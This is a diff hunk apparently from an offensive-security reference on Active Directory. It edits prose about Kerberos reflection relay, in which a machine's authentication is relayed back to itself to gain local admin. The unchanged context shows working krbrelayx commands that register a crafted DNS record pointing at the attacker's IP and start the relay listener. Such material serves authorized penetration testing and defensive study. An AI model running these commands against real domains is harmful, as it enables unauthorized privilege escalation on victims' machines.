@@ -43,9 +43,9 @@ but connect to (and hand its ticket to) the attacker's rogue record:
 variant) — relays a machine's Kerberos authentication *back to itself*,
 granting local admin, by registering a DNS record that resolves to the
 attacker while sidestepping the loopback/self-authentication checks
-Windows applies. Requires a patched `krbrelayx` that strips
-`MechType`/token-OID negotiation so the target accepts pure Kerberos
-instead of falling back to NTLM:
+Windows applies (the coerced name, and the NTLM form: `references/relay-ntlm.md` § NTLM reflection). Requires a
+patched `krbrelayx` that strips `MechType`/token-OID negotiation so the target accepts pure Kerberos instead of
+falling back to NTLM:
 ```bash
 /opt/tools/krbrelayx/venv/bin/python3 /opt/tools/krbrelayx/dnstool.py -u "$DOMAIN\\$USER" -p pass $DC_IP -a add -r "target1UWhRC...AAAA" -d $ATTACKER_IP
 /opt/tools/krbrelayx/venv/bin/python3 /opt/tools/krbrelayx/krbrelayx.py -t TARGET.DOMAIN.LOCAL   # operator-run (references/relay-lateral-movement.md § Listener Ports); SMB2 is on by default (only -no-smb2support exists)
